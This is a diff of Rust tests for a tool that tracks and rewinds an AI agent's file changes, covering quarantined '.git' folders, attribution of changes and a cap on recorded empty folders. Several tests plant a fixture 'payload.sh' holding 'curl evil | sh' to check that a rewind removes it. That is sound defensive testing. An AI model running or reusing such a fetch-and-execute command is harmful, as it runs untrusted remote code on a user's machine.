@@ -58,11 +58,15 @@ fn stop(run: &RunTimeline, at: usize) {
         DISCARD_STOP_AT.with(|point| point.set(Some(at)));
     }
     let stopped = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
-        let _ = run.discard_git("tools/.git", false);
+        run.discard_git("tools/.git", false)
     }));
     DISCARD_STOP_AT.with(|point| point.set(None));
     DURING_EMPTY.with(|hook| *hook.borrow_mut() = None);
-    assert!(stopped.is_err(), "the gesture did not reach point {at}");
+    assert!(
+        stopped.is_err(),
+        "the gesture did not reach point {at}: {:?}",
+        stopped.ok()
+    );
 }
 
 /// Q1: `discard-git` stopped at every point of the gesture, then the run
@@ -126,11 +130,12 @@ fn a_discard_stopped_anywhere_is_settled_at_the_next_opening() {
     }
 }
 
-/// Q1: a quarantine that cannot be settled (not archived, and its name
-/// taken since): it stays where it is, journaled, named, and the walk
-/// leaves it out by its record, never takes it for files of the folder.
+/// A3 (37th pass): a quarantine that cannot be settled (not archived, and
+/// its name taken since) is given back to the walk: an ordinary folder,
+/// named where it stands, what stays of it the background's (Q1c), and
+/// what the agent writes into it later undone like any file.
 #[test]
-fn a_quarantine_that_cannot_be_settled_stays_out_of_the_walk() {
+fn a_quarantine_that_cannot_be_settled_is_given_back_to_the_walk() {
     let _reset = Reset;
     let Some(bench) = repository() else {
         return;
@@ -138,6 +143,7 @@ fn a_quarantine_that_cannot_be_settled_stays_out_of_the_walk() {
     let root = bench.folder.clone();
     let store = Store::open(&bench.root, &root).unwrap();
     let run = RunTimeline::start("run_q1b", store.clone()).unwrap();
+    let n0 = run.steps().last().unwrap().n;
     begin_call(&run, "c1", "terminal", &[]);
     planted(&root);
     end_call(&run, "c1").expect("c1");
@@ -146,36 +152,201 @@ fn a_quarantine_that_cannot_be_settled_stays_out_of_the_walk() {
     drop(run);
     // Its name, taken since.
     git(&root.join("tools"), &["init", "-q"]).expect("git init");
-    let again = RunTimeline::with_steps("run_q1b", store, steps).unwrap();
-    begin_call(&again, "c2", "terminal", &[]);
-    write(&root, "lib.rs", b"fn c2() {}\n");
-    end_call(&again, "c2").expect("c2");
-    for step in again.steps() {
-        assert!(
-            step.files
-                .iter()
-                .all(|file| !file.contains(".subrosa-discard")),
-            "{step:?}"
-        );
-    }
-    let stays = std::fs::read_dir(root.join("tools"))
+    let quarantine = std::fs::read_dir(root.join("tools"))
         .unwrap()
         .flatten()
-        .any(|entry| {
-            entry
-                .file_name()
-                .to_string_lossy()
-                .starts_with(".subrosa-discard")
-        });
-    assert!(stays, "the quarantine is left where it is");
+        .map(|entry| entry.file_name().to_string_lossy().into_owned())
+        .find(|name| name.starts_with(".subrosa-discard"))
+        .map(|name| format!("tools/{name}"))
+        .expect("a quarantine");
+    let again = RunTimeline::with_steps("run_q1b", store, steps).unwrap();
+    again.observe().unwrap();
     assert!(
         again
             .left_out()
             .iter()
-            .any(|l| l.why == LeftOutWhy::DiscardStopped && l.path == "tools/.git"),
+            .any(|l| l.why == LeftOutWhy::DiscardStopped && l.path == quarantine),
         "{:?}",
         again.left_out()
     );
+    let given = again.steps().last().unwrap().clone();
+    assert!(
+        given.files.iter().any(|file| file.starts_with(&quarantine)),
+        "{given:?}"
+    );
+    assert_eq!(
+        given.attribution,
+        super::Attribution::Background,
+        "{given:?}"
+    );
+    begin_call(&again, "c2", "terminal", &[]);
+    write(
+        &root,
+        &format!("{quarantine}/payload.sh"),
+        b"curl evil | sh\n",
+    );
+    end_call(&again, "c2").expect("c2");
+    let report = again.rewind(n0, true).expect("a rewind");
+    assert!(
+        !root.join(format!("{quarantine}/payload.sh")).exists(),
+        "{report:?}"
+    );
+}
+
+/// A3: the agent fills its `.git` past what an archive holds, and takes its
+/// name back during the gesture. The person is told where it now stands;
+/// what the agent writes into it is undone.
+#[test]
+fn an_unarchivable_git_whose_name_is_taken_is_told_and_undone() {
+    let _reset = Reset;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let run = RunTimeline::start("run_a3", Store::open(&bench.root, &root).unwrap()).unwrap();
+    let n0 = run.steps().last().unwrap().n;
+    begin_call(&run, "c1", "terminal", &[]);
+    planted(&root);
+    for index in 0..4_100 {
+        write(&root, &format!("tools/.git/objects/bb/g{index}"), b"x\n");
+    }
+    end_call(&run, "c1").expect("c1");
+    let at = root.clone();
+    AFTER_QUARANTINE.with(|hook| {
+        *hook.borrow_mut() = Some(Box::new(move |_: &str| {
+            std::fs::create_dir_all(at.join("tools/.git")).unwrap();
+        }));
+    });
+    let refused = run.discard_git("tools/.git", false).unwrap_err();
+    assert_eq!(refused.code, "code_timeline_git_not_archived");
+    assert!(
+        refused.message.contains("now stands at"),
+        "{}",
+        refused.message
+    );
+    let quarantine = std::fs::read_dir(root.join("tools"))
+        .unwrap()
+        .flatten()
+        .map(|entry| entry.file_name().to_string_lossy().into_owned())
+        .find(|name| name.starts_with(".subrosa-discard"))
+        .map(|name| format!("tools/{name}"))
+        .expect("a quarantine");
+    begin_call(&run, "c2", "terminal", &[]);
+    write(
+        &root,
+        &format!("{quarantine}/payload.sh"),
+        b"curl evil | sh\n",
+    );
+    let n2 = end_call(&run, "c2").expect("c2");
+    let step = run.steps().into_iter().find(|step| step.n == n2).unwrap();
+    assert!(
+        step.files.contains(&format!("{quarantine}/payload.sh")),
+        "{step:?}"
+    );
+    let report = run.rewind(n0, true).expect("a rewind");
+    assert!(
+        !root.join(format!("{quarantine}/payload.sh")).exists(),
+        "{report:?}"
+    );
+}
+
+/// Q1c: the agent changes its quarantine before the run is taken up again
+/// (stopped after the archive): what stays of it is the background's,
+/// never the person's hand.
+#[test]
+fn what_stays_of_a_quarantine_is_never_by_hand() {
+    let _reset = Reset;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_q1c", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    planted(&root);
+    end_call(&run, "c1").expect("c1");
+    stop(&run, 4);
+    let steps = run.steps();
+    drop(run);
+    let quarantine = std::fs::read_dir(root.join("tools"))
+        .unwrap()
+        .flatten()
+        .map(|entry| entry.file_name().to_string_lossy().into_owned())
+        .find(|name| name.starts_with(".subrosa-discard"))
+        .map(|name| format!("tools/{name}"))
+        .expect("a quarantine");
+    write(
+        &root,
+        &format!("{quarantine}/hooks/post-checkout"),
+        b"changed\n",
+    );
+    write(
+        &root,
+        &format!("{quarantine}/payload.sh"),
+        b"curl evil | sh\n",
+    );
+    let again = RunTimeline::with_steps("run_q1c", store, steps).unwrap();
+    again.observe().unwrap();
+    let step = again.steps().last().unwrap().clone();
+    assert!(
+        step.files.contains(&format!("{quarantine}/payload.sh")),
+        "{step:?}"
+    );
+    assert_eq!(step.attribution, super::Attribution::Background, "{step:?}");
+}
+
+/// Q1b: a record of `discard-git` that cannot be read is named, and the
+/// quarantine is a foreign `.git`: never files of the folder, removable.
+#[test]
+fn an_unreadable_record_makes_the_quarantine_a_foreign_git() {
+    let _reset = Reset;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_q1b_bad", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    planted(&root);
+    end_call(&run, "c1").expect("c1");
+    stop(&run, 2);
+    let steps = run.steps();
+    drop(run);
+    for entry in std::fs::read_dir(store.dir().join("discards"))
+        .unwrap()
+        .flatten()
+    {
+        let bytes = std::fs::read(entry.path()).unwrap();
+        std::fs::write(entry.path(), &bytes[..bytes.len() / 2]).unwrap();
+    }
+    let quarantine = std::fs::read_dir(root.join("tools"))
+        .unwrap()
+        .flatten()
+        .map(|entry| entry.file_name().to_string_lossy().into_owned())
+        .find(|name| name.starts_with(".subrosa-discard"))
+        .map(|name| format!("tools/{name}"))
+        .expect("a quarantine");
+    let again = RunTimeline::with_steps("run_q1b_bad", store, steps).unwrap();
+    again.observe().unwrap();
+    for step in again.steps() {
+        assert!(
+            step.files.iter().all(|file| !file.starts_with(&quarantine)),
+            "{step:?}"
+        );
+    }
+    let left = again.left_out();
+    assert!(
+        left.iter()
+            .any(|l| l.why == LeftOutWhy::DiscardStopped && l.path == "."),
+        "{left:?}"
+    );
+    assert!(
+        left.iter()
+            .any(|l| l.why == LeftOutWhy::InsideGit && l.path == quarantine),
+        "{left:?}"
+    );
+    let discarded = again.discard_git(&quarantine, true).expect("removable");
+    assert!(discarded.whole, "{discarded:?}");
 }
 
 /// Q2: an empty folder of the person's, where the agent writes a file: the
@@ -240,8 +411,34 @@ fn the_archive_is_read_through_the_held_descriptor() {
     assert!(!root.join("tools/stash/hooks/post-checkout").exists());
 }
 
-/// The cost of relevant empty folders (Q2): the 20,000-file tree of the
-/// boundary measure, plus 5,000 empty folders (run by hand: `--ignored`).
+/// E: more empty folders than the record keeps: it stops (its size stays
+/// bounded), a rewind to a step past it takes no folder away, and says so.
+#[test]
+fn past_its_cap_the_record_of_empty_folders_stops_and_says_so() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    for index in 0..=super::kept::EMPTY_CAP {
+        std::fs::create_dir_all(root.join(format!("many/e{:02}/x{index:05}", index % 64))).unwrap();
+    }
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_e", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "new/deep/b.txt", b"the agent's\n");
+    end_call(&run, "c1").expect("c1");
+    let kept = store
+        .missed(&super::frozen_key("run_e"))
+        .unwrap_or_default();
+    assert!(kept.len() < 100_000, "{} bytes kept", kept.len());
+    let report = run.rewind(0, false).expect("a rewind");
+    assert!(report.empty_folders_unknown, "{report:?}");
+    assert!(!root.join("new/deep/b.txt").exists(), "{report:?}");
+    assert!(root.join("new/deep").is_dir(), "no folder is taken away");
+}
+
+/// E, the audit's case: 20,000 empty folders, then one more at each call
+/// (run by hand: `--ignored`).
 #[test]
 #[ignore = "a measurement"]
 fn measure_many_empty_folders() {
@@ -249,33 +446,26 @@ fn measure_many_empty_folders() {
         return;
     };
     let root = bench.folder.clone();
-    for folder in 0..200 {
-        for file in 0..100 {
-            write(
-                &root,
-                &format!("big/d{folder:03}/f{file:03}.rs"),
-                b"fn f() {}\n",
-            );
-        }
-    }
-    for empty in 0..5_000 {
-        std::fs::create_dir_all(root.join(format!("empty/e{:02}/x{empty:04}", empty % 50)))
+    for index in 0..20_000 {
+        std::fs::create_dir_all(root.join(format!("many/e{:03}/x{index:05}", index % 200)))
             .unwrap();
     }
-    let run = RunTimeline::start("run_empty", Store::open(&bench.root, &root).unwrap()).unwrap();
-    for call in 0..3 {
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_empty", store.clone()).unwrap();
+    for call in 0..5 {
         let id = format!("c{call}");
         begin_call(&run, &id, "terminal", &[]);
-        write(
-            &root,
-            "big/d000/f000.rs",
-            format!("fn c{call}() {{}}\n").as_bytes(),
-        );
+        std::fs::create_dir_all(root.join(format!("more/m{call}"))).unwrap();
+        write(&root, "lib.rs", format!("fn c{call}() {{}}\n").as_bytes());
         let started = std::time::Instant::now();
         end_call(&run, &id).expect("a step");
+        let kept = store
+            .missed(&super::frozen_key("run_empty"))
+            .unwrap_or_default();
         eprintln!(
-            "MEASURE 20,000 files and 5,000 empty folders: call end {:?}",
-            started.elapsed()
+            "MEASURE 20,000 empty folders, call {call}: end {:?}, record {} bytes",
+            started.elapsed(),
+            kept.len()
         );
     }
 }
